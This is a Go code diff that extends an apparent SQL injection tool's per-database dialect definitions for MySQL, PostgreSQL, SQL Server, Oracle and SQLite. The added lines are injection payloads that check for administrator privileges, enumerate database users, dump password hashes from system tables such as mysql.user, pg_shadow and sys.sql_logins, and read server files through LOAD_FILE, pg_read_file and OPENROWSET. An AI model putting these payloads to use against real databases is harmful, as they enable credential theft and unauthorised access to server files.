@@ -39,6 +39,10 @@ type Dialect struct {
 	Length      func(expr string) string
 	TimeGate    func(cond string, seconds int) string
 	ErrorExpr   func(marker, expr string) string
+	IsDBA       string
+	Users       func() string
+	Passwords   func() string
+	ReadFile    func(path string) string
 }
 
 func quoteSingle(value string) string {
@@ -93,6 +97,16 @@ func mysql() Dialect {
 		ErrorExpr: func(marker, expr string) string {
 			return " AND extractvalue(1,CONCAT(0x7e," + quoteSingle(marker) + ",(" + expr + ")))"
 		},
+		IsDBA: "(SELECT IF(COUNT(*)>0,'true','false') FROM information_schema.user_privileges WHERE privilege_type='SUPER' AND grantee LIKE CONCAT('%',SUBSTRING_INDEX(CURRENT_USER(),'@',1),'%'))",
+		Users: func() string {
+			return "(SELECT GROUP_CONCAT(DISTINCT user SEPARATOR 0x0a) FROM mysql.user)"
+		},
+		Passwords: func() string {
+			return "(SELECT GROUP_CONCAT(user,0x7c,authentication_string SEPARATOR 0x0a) FROM mysql.user)"
+		},
+		ReadFile: func(path string) string {
+			return "(SELECT LOAD_FILE(" + quoteSingle(path) + "))"
+		},
 	}
 }
 
@@ -145,6 +159,16 @@ func postgres() Dialect {
 		},
 		ErrorExpr: func(marker, expr string) string {
 			return " AND CAST((" + quoteSingle(marker) + "||" + text(expr) + ") AS int)=1"
+		},
+		IsDBA: "(SELECT CASE WHEN usesuper THEN 'true' ELSE 'false' END FROM pg_user WHERE usename=current_user)",
+		Users: func() string {
+			return "(SELECT string_agg(usename,chr(10)) FROM pg_user)"
+		},
+		Passwords: func() string {
+			return "(SELECT string_agg(usename||chr(124)||COALESCE(passwd,'')," + "chr(10)) FROM pg_shadow)"
+		},
+		ReadFile: func(path string) string {
+			return "(SELECT pg_read_file(" + quoteSingle(path) + "))"
 		},
 	}
 }
@@ -199,6 +223,16 @@ func sqlserver() Dialect {
 		ErrorExpr: func(marker, expr string) string {
 			return " AND CONVERT(int,(" + quoteSingle(marker) + "+" + text(expr) + "))=1"
 		},
+		IsDBA: "(SELECT CAST(IS_SRVROLEMEMBER('sysadmin') AS NVARCHAR(10)))",
+		Users: func() string {
+			return "(SELECT STRING_AGG(CAST(name AS NVARCHAR(4000)),CHAR(10)) FROM sys.sql_logins)"
+		},
+		Passwords: func() string {
+			return "(SELECT STRING_AGG(CAST(name AS NVARCHAR(4000))+CHAR(124)+CONVERT(NVARCHAR(4000),password_hash,1),CHAR(10)) FROM sys.sql_logins)"
+		},
+		ReadFile: func(path string) string {
+			return "(SELECT BulkColumn FROM OPENROWSET(BULK " + quoteSingle(path) + ",SINGLE_CLOB) AS x)"
+		},
 	}
 }
 
@@ -250,6 +284,14 @@ func oracle() Dialect {
 			return " AND (SELECT CASE WHEN (" + cond + ") THEN DBMS_PIPE.RECEIVE_MESSAGE('a'," + strconv.Itoa(seconds) + ") ELSE 1 END FROM dual)=1"
 		},
 		ErrorExpr: nil,
+		IsDBA:     "(SELECT CASE WHEN COUNT(*)>0 THEN 'true' ELSE 'false' END FROM session_roles WHERE role='DBA')",
+		Users: func() string {
+			return "(SELECT LISTAGG(username,chr(10)) WITHIN GROUP (ORDER BY username) FROM all_users)"
+		},
+		Passwords: func() string {
+			return "(SELECT LISTAGG(name||chr(124)||password,chr(10)) WITHIN GROUP (ORDER BY name) FROM sys.user$ WHERE password IS NOT NULL)"
+		},
+		ReadFile: nil,
 	}
 }
 
@@ -298,6 +340,10 @@ func sqlite() Dialect {
 		},
 		TimeGate:  nil,
 		ErrorExpr: nil,
+		IsDBA:     "(SELECT 'true')",
+		Users:     nil,
+		Passwords: nil,
+		ReadFile:  nil,
 	}
 }
 
